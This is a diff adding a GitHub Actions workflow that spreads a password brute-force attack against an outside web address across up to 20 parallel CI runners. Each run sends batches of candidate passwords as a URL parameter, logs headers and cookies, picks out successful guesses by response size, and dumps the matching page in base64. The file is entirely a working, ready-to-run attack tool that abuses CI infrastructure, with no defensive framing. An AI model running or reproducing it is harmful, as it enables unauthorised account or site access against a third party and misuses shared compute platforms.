@@ -1,0 +1,40 @@
+name: sd
+on:
+  workflow_dispatch:
+    inputs:
+      batches:
+        description: 'json array of comma-joined md5 batches'
+        required: true
+      tag:
+        description: tag
+        required: false
+        default: s
+permissions: {}
+jobs:
+  s:
+    runs-on: ubuntu-latest
+    timeout-minutes: 12
+    strategy:
+      fail-fast: false
+      max-parallel: 20
+      matrix:
+        batch: ${{ fromJSON(inputs.batches) }}
+    steps:
+      - name: fire
+        env:
+          BATCH: ${{ matrix.batch }}
+          TAG: ${{ inputs.tag }}
+        run: |
+          echo "TAG=$TAG IP=$(curl -s --max-time 10 https://api.ipify.org)"
+          UB='https://qwsfgsys.payyouyu.cc/'
+          echo "$BATCH" | tr ',' '\n' | while read pw; do
+            [ -z "$pw" ] && continue
+            o=$(curl -sk -m 25 -o /tmp/b -D /tmp/h -w '%{http_code}|%{size_download}' "$UB?password=$pw")
+            sz=$(echo "$o" | cut -d'|' -f2)
+            md=$(md5sum /tmp/b | cut -d' ' -f1)
+            loc=$(grep -i '^location' /tmp/h | tr -d '\r')
+            sc=$(grep -i '^set-cookie' /tmp/h | tr -d '\r')
+            echo "RES TAG=$TAG PW=$pw R=$o MD5=$md LOC=$loc SETC=$sc"
+            if [ "$sz" != "10210" ] && [ "$sz" != "1176" ]; then echo "HIT TAG=$TAG PW=$pw"; echo "HITB64=$(base64 -w0 /tmp/b)"; fi
+            sleep 9
+          done
